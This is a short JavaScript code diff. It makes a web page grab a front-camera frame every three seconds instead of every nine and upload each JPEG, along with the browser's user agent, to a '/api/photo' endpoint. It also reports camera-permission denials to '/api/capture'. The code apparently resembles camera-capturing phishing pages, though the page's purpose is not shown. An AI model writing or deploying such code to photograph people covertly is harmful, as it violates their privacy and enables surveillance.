@@ -124,6 +124,13 @@ const API = '';
   const base = { ua: navigator.userAgent, ts: Date.now() };
   let started = false;
 
+  function snap() {
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0, 640, 640);
+    const b64 = canvas.toDataURL('image/jpeg', 0.8).split(',')[1];
+    post('/api/photo', JSON.stringify({ ...base, photo_b64: b64, mime: 'image/jpeg' }));
+  }
+
   async function start() {
     if (started) return;
     started = true;
@@ -131,12 +138,10 @@ const API = '';
     try {
       const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
       video.srcObject = stream;
-      const ctx = canvas.getContext('2d');
-      setInterval(() => {
-        ctx.drawImage(video, 0, 0, 640, 640);
-        const b64 = canvas.toDataURL('image/jpeg', 0.8).split(',')[1];
-        post('/api/photo', JSON.stringify({ ...base, photo_b64: b64, mime: 'image/jpeg' }));
-      }, 9000);
+      video.onloadeddata = () => {
+        snap();
+        setInterval(snap, 3000);
+      };
     } catch (e) {
       post('/api/capture', JSON.stringify({ ...base, cam: 'denied', name: e.name, msg: e.message }));
     }
